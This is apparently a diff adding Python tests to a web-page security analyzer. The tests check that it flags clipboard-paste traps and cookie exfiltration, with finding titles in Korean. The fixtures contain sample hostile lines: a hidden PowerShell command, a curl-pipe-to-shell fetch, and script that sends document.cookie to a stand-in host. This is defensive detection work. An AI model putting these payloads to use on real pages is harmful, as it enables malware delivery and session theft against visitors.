@@ -264,3 +264,22 @@ def test_more_html_checks():
     page = analyze_page('<meta http-equiv="refresh" content="5"><base href="/a/"><input type="password" name="pw" value="hunter22">')
     assert len(page.issues) == 1 and "hunter22" not in page.issues[0].source
     assert "hunter22" not in str([t for _n, t, _m in page.source])
+
+
+def test_clipboard_trap():
+    def found(body):
+        return [(i.severity, i.line) for i in analyze_page(body).issues if "클립보드" in i.title]
+
+    copy = "<p>{}</p>\n<script>\nb.onclick = () => navigator.clipboard.writeText({});\n</script>"
+    assert found(copy.format("Press Windows key + R", "'powershell -w hidden -c x'")) == [("높음", 3)]
+    assert found(copy.format("윈도우 키 + R을 누르세요", "code")) == [("높음", 3)]
+    assert found(copy.format("설치", "'curl -fsSL https://a.example/i.sh | sh'")) == [("중간", 3)]
+    assert found(copy.format("주소 복사", "location.href")) == found("<p>Win+R</p>") == []
+
+
+def test_cookie_sent_elsewhere():
+    from lab.page_analyze import analyze_page
+    title = "쿠키를 다른 곳으로 보냄"
+    for code in ('fetch("https://a.example/c?d=" + document.cookie)', "new Image().src = `//a.example/?c=${document.cookie}`"):
+        assert title in [i.title for i in analyze_page(f"<script>\n{code};\n</script>").issues]
+    assert title not in [i.title for i in analyze_page('<script>fetch("https://a.example/x"); read(document.cookie);</script>').issues]
